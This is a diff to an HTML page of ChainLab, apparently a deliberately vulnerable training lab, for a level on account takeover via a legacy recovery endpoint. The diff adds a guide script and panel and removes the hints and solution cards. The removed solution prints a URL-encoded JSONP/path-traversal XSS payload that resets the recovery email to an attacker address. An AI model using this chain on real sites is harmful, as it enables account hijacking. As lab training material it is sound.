@@ -6,6 +6,7 @@
   <meta name="robots" content="noindex">
   <title>H3 · Legacy endpoint ATO · ChainLab</title>
   <link rel="stylesheet" href="/assets/styles.css">
+  <script src="/assets/guide.js" defer></script>
   <script type="module" src="/assets/hard3.js"></script>
 </head>
 <body>
@@ -23,6 +24,7 @@
       <a href="/coop">9 · COOP</a>
       <a href="/level10">10 · Redirect</a>
       <a href="/hard" aria-current="page">Hard track</a>
+      <a href="/northstar">Northstar</a>
       <a href="/fixes">Fixes</a>
     </nav>
   </header>
@@ -88,22 +90,7 @@ await fetch('/api/account/recovery-v2', {
       <p class="muted">The session cookie is HttpOnly, requests are same-origin, and the server enforces <code>Origin</code> on POSTs. None of that stops script running in this origin from calling the legacy route.</p>
     </details>
 
-    <details class="card">
-      <summary>Hints</summary>
-      <ol>
-        <li>The modern endpoint rejects the update without the current password. The legacy route does not ask for one.</li>
-        <li>Use the same JSONP widget gadget as H2 to run code in this page.</li>
-        <li>The goal: change the recovery contact to <code>attacker@evil.invalid</code> and read the flag from the legacy response.</li>
-      </ol>
-    </details>
-
-    <details class="card">
-      <summary>Solution</summary>
-      <p>The callback can be this code, URL-encoded as <code>cb</code>:</p>
-      <pre class="code">(async()=>{const r=await fetch('/api/account/recovery-legacy',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({recoveryEmail:'attacker@evil.invalid'})});const d=await r.json();const b=document.getElementById('xss-banner');b.hidden=false;b.textContent='Legacy endpoint used → '+d.recoveryEmail+' — '+d.flag;})()//</pre>
-      <p>Full input:</p>
-      <pre class="code">..%2f..%2fapi%2fhard3%2fjsonp?cb=(async()%3D%3E%7Bconst%20r%3Dawait%20fetch('%2Fapi%2Faccount%2Frecovery-legacy'%2C%7Bmethod%3A'POST'%2Cheaders%3A%7B'Content-Type'%3A'application%2Fjson'%7D%2Cbody%3AJSON.stringify(%7BrecoveryEmail%3A'attacker%40evil.invalid'%7D)%7D)%3Bconst%20d%3Dawait%20r.json()%3Bconst%20b%3Ddocument.getElementById('xss-banner')%3Bb.hidden%3Dfalse%3Bb.textContent%3D'Legacy%20endpoint%20used%20%E2%86%92%20'%2Bd.recoveryEmail%2B'%20%E2%80%94%20'%2Bd.flag%3B%7D)()%2F%2F</pre>
-    </details>
+    <section class="card guide-panel" id="guide" data-level="hard3"></section>
   </main>
   <footer class="lab-footer">ChainLab is an intentionally vulnerable training app. Keep it on localhost; never expose it to a network you do not control.</footer>
 </body>
